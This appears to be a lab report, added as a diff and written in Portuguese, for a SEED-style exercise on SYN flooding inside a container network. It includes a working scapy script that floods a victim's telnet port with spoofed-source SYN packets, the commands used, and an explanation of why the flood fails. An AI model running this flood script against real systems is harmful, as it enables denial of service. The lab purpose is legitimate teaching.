@@ -1,0 +1,47 @@
+========================================
+TASK 1.1 - SYN Flooding Attack (Python)
+========================================
+
+CONFIGURACAO DO AMBIENTE:
+  Attacker : seed-attacker (10.9.0.1, host mode)
+  Victim   : victim-10.9.0.5 (SYN cookies=0, backlog=80)
+  User1    : user1-10.9.0.6
+
+SCRIPT synflood.py (completado conforme PDF):
+  #!/bin/env python3
+  from scapy.all import IP, TCP, send
+  from ipaddress import IPv4Address
+  from random import getrandbits
+
+  ip  = IP(dst="10.9.0.5")
+  tcp = TCP(dport=23, flags='S')
+  pkt = ip/tcp
+
+  while True:
+      pkt[IP].src    = str(IPv4Address(getrandbits(32)))  # IP spoofado aleatorio
+      pkt[TCP].sport = getrandbits(16)                    # porta aleatoria
+      pkt[TCP].seq   = getrandbits(32)                    # seq aleatorio
+      send(pkt, verbose=0)
+
+EXECUCAO:
+  [attacker]# python3 /volumes/synflood.py   (4 instancias paralelas)
+  [victim]  # sysctl -w net.ipv4.tcp_max_syn_backlog=80
+
+RESULTADO:
+  SYN_RECV count: 0 (mesmo com 4 instancias e backlog reduzido)
+
+  Tentativa de telnet durante ataque:
+    Trying 10.9.0.5...
+    Connected to 10.9.0.5.
+    Escape character is '^]'.
+    Connection closed by foreign host.
+
+OBSERVACAO (conforme PDF - Note A):
+  Python e lento demais para encher a fila antes do mecanismo de
+  retransmissao TCP limpa-la (tcp_synack_retries=5). O kernel tambem
+  reserva 1/4 do backlog para "proven destinations" (cache TCP), o que
+  protege clientes conhecidos mesmo sem SYN cookie.
+  
+  O ataque com Python falha porque a taxa de envio e menor que a taxa
+  de limpeza da fila pelo kernel. Multiplas instancias paralelas nao
+  resolvem o problema de forma eficiente.
